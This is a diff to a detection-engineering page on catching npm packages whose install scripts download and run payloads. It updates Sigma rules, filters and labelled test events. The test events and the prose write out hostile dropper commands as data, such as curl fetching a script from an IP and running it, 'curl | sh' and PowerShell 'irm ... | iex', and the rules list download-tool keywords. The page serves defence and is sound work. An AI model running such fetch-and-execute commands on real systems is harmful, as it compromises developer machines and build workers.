@@ -2,8 +2,8 @@
 icon: shield
 title: Package install scripts
 description: Catch npm packages whose install scripts download and run a payload on developer machines and build workers.
-badges: ["T1195.002", "npm", "macOS", "Linux", "Windows", "filters"]
-attack: ["T1195.002"]
+badges: ["T1195.001", "npm", "macOS", "Linux", "Windows", "filters"]
+attack: ["T1195.001"]
 ---
 
 > [!TIP] Page summary
@@ -48,6 +48,7 @@ level: high
 [
   {"_expect": false, "_note": "npm runs the package's install hook, as it does for harmless packages", "Image": "/bin/sh", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node /usr/local/bin/npm install axios", "CommandLine": "sh -c node setup.js", "User": "jdoe"},
   {"_expect": true, "_note": "The Linux dropper downloads and starts its payload", "Image": "/bin/sh", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node setup.js", "CommandLine": "/bin/sh -c curl -o /tmp/ld.py -s http://203.0.113.40:8000/6202033 && nohup python3 /tmp/ld.py > /dev/null 2>&1 &", "User": "builder"},
+  {"_expect": false, "_note": "curl runs next, and its parent is the dropper's shell. The event above is the one to catch", "Image": "/usr/bin/curl", "ParentImage": "/bin/sh", "ParentCommandLine": "/bin/sh -c curl -o /tmp/ld.py -s http://203.0.113.40:8000/6202033 && nohup python3 /tmp/ld.py > /dev/null 2>&1 &", "CommandLine": "curl -o /tmp/ld.py -s http://203.0.113.40:8000/6202033", "User": "builder"},
   {"_expect": true, "_note": "The macOS dropper starts its AppleScript", "Image": "/bin/sh", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node setup.js", "CommandLine": "/bin/sh -c nohup osascript \"/tmp/6202033\" > /dev/null 2>&1 &", "User": "jdoe"},
   {"_expect": false, "_note": "A developer downloads a file by hand", "Image": "/usr/bin/curl", "ParentImage": "/bin/zsh", "ParentCommandLine": "-zsh", "CommandLine": "curl -O https://example.com/data.json", "User": "jdoe"}
 ]
@@ -60,14 +61,15 @@ Before reading on, try to match both droppers with fields that are on their own 
 > [!SUCCESS]- Show the answer
 > Match the shell that `node` starts, and read the download from the shell's own command line. Node's `exec()` runs its command through `/bin/sh -c` on macOS and Linux, so one event holds the parent, the shell and the payload's command.
 
-```sigma live focus="6-19"
+```sigma live focus="6-26"
 title: node starts a shell that downloads or runs AppleScript
 id: e4b06c92-8d17-4a5f-b3c8-51f7a9d0e263
 logsource:
   category: process_creation
 detection:
-  selection_shell:
+  selection_parent:
     ParentImage|endswith: '/node'
+  selection_shell:
     Image|endswith:
       - '/sh'
       - '/bash'
@@ -78,20 +80,27 @@ detection:
       - 'curl '
       - 'wget '
       - 'osascript '
-  condition: all of selection_*
+  selection_direct:
+    Image|endswith:
+      - '/curl'
+      - '/wget'
+      - '/osascript'
+  condition: selection_parent and ((selection_shell and selection_command) or selection_direct)
 level: high
 ```
 ```json events
 [
   {"_expect": false, "_note": "npm runs the package's install hook, as it does for harmless packages", "Image": "/bin/sh", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node /usr/local/bin/npm install axios", "CommandLine": "sh -c node setup.js", "User": "jdoe"},
   {"_expect": true, "_note": "The Linux dropper downloads and starts its payload", "Image": "/bin/sh", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node setup.js", "CommandLine": "/bin/sh -c curl -o /tmp/ld.py -s http://203.0.113.40:8000/6202033 && nohup python3 /tmp/ld.py > /dev/null 2>&1 &", "User": "builder"},
+  {"_expect": false, "_note": "curl runs next, and its parent is the dropper's shell. The event above is the one to catch", "Image": "/usr/bin/curl", "ParentImage": "/bin/sh", "ParentCommandLine": "/bin/sh -c curl -o /tmp/ld.py -s http://203.0.113.40:8000/6202033 && nohup python3 /tmp/ld.py > /dev/null 2>&1 &", "CommandLine": "curl -o /tmp/ld.py -s http://203.0.113.40:8000/6202033", "User": "builder"},
   {"_expect": true, "_note": "The macOS dropper starts its AppleScript", "Image": "/bin/sh", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node setup.js", "CommandLine": "/bin/sh -c nohup osascript \"/tmp/6202033\" > /dev/null 2>&1 &", "User": "jdoe"},
   {"_expect": true, "_note": "A package puts the download straight into its postinstall field", "Image": "/bin/sh", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node /usr/local/bin/npm install", "CommandLine": "sh -c curl -s http://203.0.113.40/i.sh | sh", "User": "builder"},
+  {"_expect": true, "_note": "A dropper calls spawn('curl'), which needs no shell", "Image": "/usr/bin/curl", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node setup.js", "CommandLine": "curl -o /tmp/ld.py http://203.0.113.40:8000/6202033", "User": "builder"},
   {"_expect": false, "_note": "The Contoso SDK fetches its native library", "Image": "/bin/sh", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node /usr/local/bin/npm ci", "CommandLine": "sh -c curl -fsSL https://artifacts.contoso.com/sdk/native.tgz -o native.tgz", "User": "builder"},
   {"_expect": false, "_note": "A local service checks its own health", "Image": "/bin/sh", "ParentImage": "/usr/local/bin/node", "ParentCommandLine": "node server.js", "CommandLine": "/bin/sh -c curl -s http://localhost:3000/health", "User": "app"}
 ]
 ```
-```yaml filter focus="7-13"
+```yaml filter focus="7-15"
 title: Known downloads from node on developer and build hosts
 logsource:
   category: process_creation
@@ -102,11 +111,13 @@ filter:
     ParentImage|endswith: '/node'
     CommandLine:
       - 'sh -c curl -fsSL https://artifacts.contoso.com/sdk/native.tgz -o native.tgz'
+      - 'curl -fsSL https://artifacts.contoso.com/sdk/native.tgz -o native.tgz'
       - '/bin/sh -c curl -s http://localhost:3000/health'
+      - 'curl -s http://localhost:3000/health'
   condition: not selection
 ```
 
-You should tune this rule on developer machines first, as coding agents and editors built on Node run `curl` through a shell all day and each one will show up in the first week of results. A filter on the word `localhost` would be shorter, and an attacker could add that word to any command. Use exact command lines. Build workers are easier, as they install the same few packages on each run, and the rule can page there from the start.
+You should tune this rule on developer machines first, as coding agents and editors built on Node run `curl` through a shell all day and are likely to show up in the first week of results. The filter lists each command twice, with and without the shell, because `sh` can replace itself with a single `curl` that then has `node` as its parent. A filter on the word `localhost` would be shorter, and an attacker could add that word to any command. Use exact command lines. Build workers are easier, as they install the same few packages on each run, and the rule can page there from the start.
 
 ## Windows install scripts
 
@@ -130,12 +141,19 @@ detection:
       - 'bitsadmin'
       - 'Invoke-WebRequest'
       - 'DownloadString'
+      - ' irm '
+      - '"irm '
+      - ' iwr '
+      - '"iwr '
+      - '|iex'
+      - '| iex'
   condition: all of selection_*
 level: high
 ```
 ```json events
 [
   {"_expect": true, "_note": "The dropper runs its VBScript", "Image": "C:\\Windows\\System32\\cmd.exe", "ParentImage": "C:\\Program Files\\nodejs\\node.exe", "ParentCommandLine": "node setup.js", "CommandLine": "C:\\Windows\\system32\\cmd.exe /d /s /c \"cscript \"C:\\Users\\jdoe\\AppData\\Local\\Temp\\6202033.vbs\" //nologo\"", "User": "CONTOSO\\jdoe"},
+  {"_expect": true, "_note": "A worm's preinstall script installs the Bun runtime", "Image": "C:\\Windows\\System32\\cmd.exe", "ParentImage": "C:\\Program Files\\nodejs\\node.exe", "ParentCommandLine": "node setup_bun.js", "CommandLine": "C:\\Windows\\system32\\cmd.exe /d /s /c \"powershell -c \"irm bun.sh/install.ps1|iex\"\"", "User": "CONTOSO\\jdoe"},
   {"_expect": false, "_note": "A build tool finishes its install", "Image": "C:\\Windows\\System32\\cmd.exe", "ParentImage": "C:\\Program Files\\nodejs\\node.exe", "ParentCommandLine": "node C:\\Program Files\\nodejs\\node_modules\\npm\\bin\\npm-cli.js install", "CommandLine": "C:\\Windows\\system32\\cmd.exe /d /s /c node install.js", "User": "CONTOSO\\jdoe"},
   {"_expect": false, "_note": "A development server asks for the version of Git", "Image": "C:\\Windows\\System32\\cmd.exe", "ParentImage": "C:\\Program Files\\nodejs\\node.exe", "ParentCommandLine": "node server.js", "CommandLine": "C:\\Windows\\system32\\cmd.exe /d /s /c \"git --version\"", "User": "CONTOSO\\jdoe"}
 ]
@@ -143,7 +161,9 @@ level: high
 
 ## Payloads without a shell
 
-A dropper that stays in JavaScript can fetch its payload with Node's own HTTP client, and both rules miss it. [Shai-Hulud 2.0](https://www.microsoft.com/en-us/security/blog/2025/12/09/shai-hulud-2-0-guidance-for-detecting-investigating-and-defending-against-the-supply-chain-attack/) comes close: its `preinstall` script downloads the Bun runtime only when the host has none, then steals credentials from a script inside Bun. Detect what such a payload has to touch.
+A dropper that stays in JavaScript can fetch its payload with Node's own HTTP client, and both rules miss it. A hook that runs `./install.sh` gets past them too, as `curl` then has the script's shell as its parent.
+
+[Shai-Hulud 2.0](https://www.microsoft.com/en-us/security/blog/2025/12/09/shai-hulud-2-0-guidance-for-detecting-investigating-and-defending-against-the-supply-chain-attack/) was visible for one step. Its `preinstall` script had a shell run `curl -fsSL https://bun.sh/install | bash`, but only on hosts without the Bun runtime, and the credential theft then ran inside Bun. Detect what such a payload has to touch.
 
 <Cards>
 <Card href="/docs/deeper/secrets-sweeps">One login reading several credential stores within minutes, whichever program does it.</Card>
@@ -162,7 +182,7 @@ Package managers now have the control that would have stopped the axios hook. Ch
 | pnpm 11 | Blocked unless `allowBuilds` lists the package | `minimumReleaseAge`, 1,440 minutes by default |
 | Bun | Blocked outside `trustedDependencies` and a built-in list | `minimumReleaseAge`, in seconds, off by default |
 
-A one-day delay is enough for most of these incidents. The axios maintainers' [timeline](https://github.com/axios/axios/issues/10636) has the first bad release at 00:21 UTC and its removal at 03:15. Neither one covers code that runs on import.
+A one-day delay is enough for most of these incidents. The axios maintainers' [timeline](https://github.com/axios/axios/issues/10636) has the first bad release at 00:21 UTC and its removal at 03:15. The delay also protects you from code that runs on import if someone catches the release in time, which blocking scripts can't do.
 
 ## Hunting tips
 
@@ -209,4 +229,4 @@ npm install
 - [Bun: Lifecycle scripts](https://github.com/oven-sh/bun/blob/main/docs/pm/lifecycle.mdx)
 - [Node.js: child_process](https://github.com/nodejs/node/blob/main/doc/api/child_process.md)
 - [Elastic: Curl Download Activity from npm Package Install](https://github.com/elastic/detection-rules/blob/main/rules/cross-platform/command_and_control_curl_download_from_npm_install.toml)
-- [ATT&CK T1195.002: Compromise Software Supply Chain](https://attack.mitre.org/techniques/T1195/002/)
+- [ATT&CK T1195.001: Compromise Software Dependencies and Development Tools](https://attack.mitre.org/techniques/T1195/001/)
